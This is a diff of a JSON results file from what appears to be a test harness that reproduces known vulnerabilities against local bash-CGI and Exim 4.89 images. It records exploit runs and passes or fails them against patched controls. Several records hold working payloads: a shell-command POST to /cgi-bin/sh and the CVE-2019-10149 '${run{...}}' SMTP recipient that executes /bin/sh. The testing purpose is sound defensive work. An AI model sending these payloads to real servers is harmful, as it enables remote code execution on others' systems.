@@ -1,36 +1,52 @@
 {
-  "commit": "c7bc9ef5d0a23a6369ae7d5b51d1b5a7161be99d",
+  "commit": "c8d5b61fb7eb13763471bb803956b5261f6477d6",
   "images": {
     "bash-4.3-base": {
       "root": "p5-bash-4.3-base-root.ext4",
-      "binary_sha256": "f214b49583d9ed959b0879fadc5163d038bbf6a8a40ce3c493c688d67a0181a3",
+      "binary_sha256": "e460e4c33b65d93530bccaffbe77a5d12597b85e8430c53f29cf3a1fd6f2ef93",
       "payload_count": 5,
-      "httpd_binary_sha256": "1767c26e90fdc212914014e90df8690a4cb392e949961e2f60b175719232f296",
+      "httpd_binary_sha256": "a814f9f81d6ff16f42b498119a302d981fe3acd35022ae3310d081280a344c6b",
       "httpd_config_sha256": "f8dee8c1fe7f3ec650f13918bcfe27efd4e5cfa21fdc7dd07551617d8096aa88",
       "bash_source_sha256": "afc687a28e0e24dc21b988fa159ff9dbcf6b7caa92ade8645cc6d5605cd024d4"
     },
     "bash-5.1.16": {
       "root": "p5-bash-5.1.16-root.ext4",
-      "binary_sha256": "6035ed1f3b026e727486dab1eaf6f52a7ddf98310276e3e11ecb27db8c4eb932",
+      "binary_sha256": "5ca1b4e25d8a9cbbb6bff4203be1b5ca40967e27729d198498ef9e9d9614a886",
       "payload_count": 5,
-      "httpd_binary_sha256": "e41639b5ccdf544b216bf501fd9a2b8c3f351e5aa7177fe591673d04995f0bab",
+      "httpd_binary_sha256": "980c9ff3bf4d6442945079503659c4ba8c162657785c15ab3a326e54be305879",
       "httpd_config_sha256": "f8dee8c1fe7f3ec650f13918bcfe27efd4e5cfa21fdc7dd07551617d8096aa88",
       "bash_source_sha256": "5bac17218d3911834520dad13cd1f85ab944e1c09ae1aba55906be1f8192f558"
+    },
+    "exim-4.89-deb9u3": {
+      "root": "p7-exim-4.89-deb9u3-root.ext4",
+      "binary_sha256": "77ae9b6c260ffccc6f3c945420bf3edf909b9f556d0b49b4578f5b8feca9765e",
+      "payload_count": 9,
+      "source_deb_sha256": "77ae9b6c260ffccc6f3c945420bf3edf909b9f556d0b49b4578f5b8feca9765e",
+      "closure_count": 22
+    },
+    "exim-4.89-deb9u7": {
+      "root": "p7-exim-4.89-deb9u7-root.ext4",
+      "binary_sha256": "b85f1ae0e8a196442c6c9a17109cb3db12b8c27af739bf1668897e2e2e632089",
+      "payload_count": 9,
+      "source_deb_sha256": "b85f1ae0e8a196442c6c9a17109cb3db12b8c27af739bf1668897e2e2e632089",
+      "closure_count": 22
     }
   },
   "replaced_legs": {},
   "scenarios": {
     "P5VulnerableTests": true,
-    "P5ControlTests": true
+    "P5ControlTests": true,
+    "P7VulnerableTests": true,
+    "P7ControlTests": true
   },
   "records": [
     {
       "scenario": "p5_positive_control",
       "apps": [
         {
-          "connections": 2,
+          "connections": 1,
           "last": "POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: 78\r\n\r\no=$(cat /etc/sovereign-image);printf \"Content-Type: text/plain\\r\\n\\r\\n%s\" \"$o\"",
-          "requests": 2
+          "requests": 1
         },
         {
           "connections": 2,
@@ -43,13 +59,13 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:43507",
-            "generation": "51abb48eee2b9f6af48cb4e57c7ed116"
+            "address": "127.0.0.1:38277",
+            "generation": "ef95048827548866650a89bf8d67931e"
           },
           "stats": {
-            "accepted": 2,
+            "accepted": 1,
             "rejected": 0,
-            "forwarded": 2,
+            "forwarded": 1,
             "failed": 0,
             "revoked": false
           }
@@ -58,8 +74,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:45733",
-            "generation": "e26ac9048284d89e9ebd9b58a78e8a3b"
+            "address": "127.0.0.1:38089",
+            "generation": "f89fbb3609bcac004f062b64d3e8ca4f"
           },
           "stats": {
             "accepted": 2,
@@ -95,8 +111,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:44129",
-            "generation": "383f0b7068a1d6158eb2c11c6e929160"
+            "address": "127.0.0.1:42449",
+            "generation": "782eca4ac594a897e8247e07153d6b6e"
           },
           "stats": {
             "accepted": 7,
@@ -110,8 +126,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:45427",
-            "generation": "3da75c6503782195b2451b80852725c6"
+            "address": "127.0.0.1:36985",
+            "generation": "241aa1a62c977613c34453f69bac4fc3"
           },
           "stats": {
             "accepted": 7,
@@ -163,8 +179,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:45325",
-            "generation": "67a8aba62a678f1e820d386ec8c4eab4"
+            "address": "127.0.0.1:35141",
+            "generation": "e8512601d0615d14f93352355ae85858"
           },
           "stats": {
             "accepted": 4,
@@ -178,8 +194,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:45791",
-            "generation": "1492161f997206b153d6856c55c55144"
+            "address": "127.0.0.1:40937",
+            "generation": "27dc23da7ea3f70e3bd7bcb35c8320cc"
           },
           "stats": {
             "accepted": 4,
@@ -219,8 +235,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:46679",
-            "generation": "bbe52a62d5010f53b0383eb5f74966f9"
+            "address": "127.0.0.1:42361",
+            "generation": "1d80eb6ad505c744de384cf2dcce5379"
           },
           "stats": {
             "accepted": 3,
@@ -234,8 +250,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:41989",
-            "generation": "f01e3c34be656d0f1af0c3626b0e0124"
+            "address": "127.0.0.1:33235",
+            "generation": "c89df5ccdf07f36de9db170a4d6f2146"
           },
           "stats": {
             "accepted": 3,
@@ -269,9 +285,9 @@
       "scenario": "p5_control_positive",
       "apps": [
         {
-          "connections": 1,
+          "connections": 2,
           "last": "POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: 78\r\n\r\no=$(cat /etc/sovereign-image);printf \"Content-Type: text/plain\\r\\n\\r\\n%s\" \"$o\"",
-          "requests": 1
+          "requests": 2
         },
         {
           "connections": 0,
@@ -284,13 +300,13 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:34621",
-            "generation": "f7e852ba1167b233758a94347d515480"
+            "address": "127.0.0.1:42057",
+            "generation": "8d98cebfd3a224639b3beb7893ec89df"
           },
           "stats": {
-            "accepted": 1,
+            "accepted": 2,
             "rejected": 0,
-            "forwarded": 1,
+            "forwarded": 2,
             "failed": 0,
             "revoked": false
           }
@@ -299,8 +315,240 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:32805",
-            "generation": "3419cf35494710d3e165af46721b6496"
+            "address": "127.0.0.1:44965",
+            "generation": "70cb20f2ca7a3d21b53d2043283148f4"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "positive_control": true,
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p7_cve_2019_10149_rce",
+      "apps": [
+        {
+          "connections": 3,
+          "last": "MAIL FROM:<>\r\nRCPT TO:<${run{\\x2Fbin\\x2Fsh\\x20-c\\x20id\\x3E\\x2Fscratch\\x2Frce-sentinel}}@l>\r\nDATA\r\nReceived:\r\nReceived:\r\n.\r\n",
+          "requests": 3
+        },
+        {
+          "connections": 3,
+          "last": "MAIL FROM:<>\r\nRCPT TO:<${run{\\x2Fbin\\x2Fsh\\x20-c\\x20id\\x3E\\x2Fscratch\\x2Frce-sentinel}}@l>\r\nDATA\r\nReceived:\r\nReceived:\r\n.\r\n",
+          "requests": 3
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:43551",
+            "generation": "ffb10464b3705fbba30724f09e855d9b"
+          },
+          "stats": {
+            "accepted": 3,
+            "rejected": 0,
+            "forwarded": 3,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:40267",
+            "generation": "3dc986e8bfce773e414d423779bbfc1b"
+          },
+          "stats": {
+            "accepted": 3,
+            "rejected": 0,
+            "forwarded": 3,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "exploit_result": "SUCCEEDED",
+      "evidence": [
+        {
+          "principal": "alpha",
+          "status": "HTTP/1.1 200 OK",
+          "sentinel_uid": "uid=65534(Debian"
+        },
+        {
+          "principal": "beta",
+          "status": "HTTP/1.1 200 OK",
+          "sentinel_uid": "uid=65534(Debian"
+        }
+      ],
+      "note": "pipe-recipient address executed via the daemon's own delivery path (CVE-2019-10149); observed host-side via the control-channel sentinel",
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p7_positive_control_smtp",
+      "apps": [
+        {
+          "connections": 3,
+          "last": "EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\nRCPT TO:<probe@sovereign.p7>\r\nDATA\r\n\r\n.\r\nQUIT\r\n",
+          "requests": 3
+        },
+        {
+          "connections": 3,
+          "last": "EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\nRCPT TO:<probe@sovereign.p7>\r\nDATA\r\n\r\n.\r\nQUIT\r\n",
+          "requests": 3
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:32881",
+            "generation": "40cd5038613464e81c20f295cfa3963c"
+          },
+          "stats": {
+            "accepted": 3,
+            "rejected": 0,
+            "forwarded": 3,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:42247",
+            "generation": "87283ec11e8299292f3a20c071a34d5c"
+          },
+          "stats": {
+            "accepted": 3,
+            "rejected": 0,
+            "forwarded": 3,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "positive_control": true,
+      "note": "the SMTP service accepts and delivers a plain message",
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p7_patched_control_no_reproduction",
+      "apps": [
+        {
+          "connections": 3,
+          "last": "MAIL FROM:<>\r\nRCPT TO:<${run{\\x2Fbin\\x2Fsh\\x20-c\\x20id\\x3E\\x2Fscratch\\x2Frce-sentinel}}@l>\r\nDATA\r\nReceived:\r\nReceived:\r\n.\r\n",
+          "requests": 3
+        },
+        {
+          "connections": 3,
+          "last": "MAIL FROM:<>\r\nRCPT TO:<${run{\\x2Fbin\\x2Fsh\\x20-c\\x20id\\x3E\\x2Fscratch\\x2Frce-sentinel}}@l>\r\nDATA\r\nReceived:\r\nReceived:\r\n.\r\n",
+          "requests": 3
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:33005",
+            "generation": "2a79c8c86a0bb3baab127e0eb07bbc1b"
+          },
+          "stats": {
+            "accepted": 3,
+            "rejected": 0,
+            "forwarded": 3,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:36863",
+            "generation": "06002af94e732fe43671de294f7e77f1"
+          },
+          "stats": {
+            "accepted": 3,
+            "rejected": 0,
+            "forwarded": 3,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "exploit_result": "FAILED",
+      "note": "identity claim holds: same SMTP bytes, DSA-4469-1 fix refuses the pipe-recipient address",
+      "attempts": 2,
+      "evidence": [
+        {
+          "principal": "alpha",
+          "status": "HTTP/1.1 200 OK",
+          "sentinel_written": false
+        },
+        {
+          "principal": "beta",
+          "status": "HTTP/1.1 200 OK",
+          "sentinel_written": false
+        }
+      ],
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p7_control_positive",
+      "apps": [
+        {
+          "connections": 3,
+          "last": "EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\nRCPT TO:<probe@sovereign.p7>\r\nDATA\r\n\r\n.\r\nQUIT\r\n",
+          "requests": 3
+        },
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:41833",
+            "generation": "df9fa7f7f302383a858a2170148802f5"
+          },
+          "stats": {
+            "accepted": 3,
+            "rejected": 0,
+            "forwarded": 3,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:39287",
+            "generation": "b1a97dcdba7fad5ee7a4e9108e9d065a"
           },
           "stats": {
             "accepted": 0,
